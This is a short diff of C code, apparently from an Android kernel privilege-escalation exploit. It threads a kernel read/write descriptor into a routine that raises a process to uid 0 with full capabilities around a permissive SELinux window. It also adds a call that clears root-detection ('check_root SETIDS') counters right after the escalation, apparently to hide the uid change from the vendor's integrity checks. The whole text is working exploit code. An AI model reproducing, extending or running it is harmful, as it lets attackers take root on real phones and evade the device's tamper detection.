@@ -1037,7 +1037,7 @@ static int rw_cap_set_full(void) {
  *   setgroups(0,NULL) -> setresgid(0) -> setresuid(0) -> verify full caps
  *   (capset full + ambient raise) -> setgroups(1,{3009}) for /proc visibility.
  * The permissive window + immediate native-AVC restore around it follow HBN. */
-static int rw_escalate_hkip(FILE *out) {
+static int rw_escalate_hkip(int fd, FILE *out) {
   uint64_t eff = 0, prm = 0, inh = 0;
   gid_t keep = 3009;
   int r1, r2, r3, sgr;
@@ -1075,6 +1075,13 @@ static int rw_escalate_hkip(FILE *out) {
           "cred_uid=%d euid=%d cap_eff=%llx cap_prm=%llx setgroups3009=%d e=%d\n",
           (int)getuid(), (int)geteuid(), (unsigned long long)eff,
           (unsigned long long)prm, sgr, errno);
+  /* HBN parity: clear check_root SETIDS counters right after the
+   * AID_SHELL/third-party -> uid 0 transition, before exec. */
+  if (checkroot_ref_clear(fd, out) != 0) {
+    fprintf(out, "checkroot_ref clear failed after hkip escalation\n");
+    fflush(out);
+    return -1;
+  }
   return 0;
 }
 
@@ -1096,7 +1103,7 @@ static int rw_run_shell(int rw_fd, const char *cmd, FILE *out, int hkip) {
         fflush(out);
         _exit(3);
       }
-      if (rw_escalate_hkip(out) != 0) {
+      if (rw_escalate_hkip(rw_fd, out) != 0) {
         (void)rw_restore_ptr(rw_fd, 1, out);
         fflush(out);
         _exit(4);
